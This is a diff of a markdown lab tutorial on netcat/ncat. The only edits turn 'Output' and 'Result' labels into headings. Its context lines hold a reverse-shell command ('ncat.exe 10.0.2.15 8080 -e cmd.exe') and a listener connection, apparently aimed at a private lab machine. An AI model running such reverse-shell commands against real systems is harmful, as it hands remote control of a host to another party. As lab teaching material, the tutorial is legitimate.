@@ -43,7 +43,7 @@ Last thing is to make sure to install/download netcat which is nc.exe, if you ha
   "C:\Program Files (x86)\Nmap\ncat.exe" 10.0.2.15 8080 -e cmd.exe
   ```
 <img width="975" height="469" alt="image" src="https://github.com/user-attachments/assets/a41cbc4e-acc6-480b-b8e8-d6a1be0f1d26" />
-Output
+### Output
 <img width="975" height="463" alt="image" src="https://github.com/user-attachments/assets/1b305b64-4d89-4d55-a5fe-52c29e91b932" />
 
 
@@ -60,7 +60,7 @@ Output
   ```
   <img width="975" height="469" alt="image" src="https://github.com/user-attachments/assets/eaea1e13-1e4d-4903-b6a6-acc6be0fc410" />
 
-## Output
+### Output
 <img width="975" height="471" alt="image" src="https://github.com/user-attachments/assets/86280167-1672-40ee-a65f-253ba97a6d8a" />
 <img width="975" height="468" alt="image" src="https://github.com/user-attachments/assets/d24aa75e-3996-4488-850f-a664eeae5d42" />
 <img width="975" height="467" alt="image" src="https://github.com/user-attachments/assets/6c8e951d-6d2a-4aad-83f3-19578e72cdf8" />
@@ -93,7 +93,7 @@ Output
   ncat 10.0.2.15 4444
   ```
 <img width="975" height="465" alt="image" src="https://github.com/user-attachments/assets/d86424ac-ebed-4c9f-a521-6ddf7b85334f" />
-Result
+### Result
 <img width="975" height="451" alt="image" src="https://github.com/user-attachments/assets/cde42d6d-5475-4173-9e82-2f7557088266" />
 
 
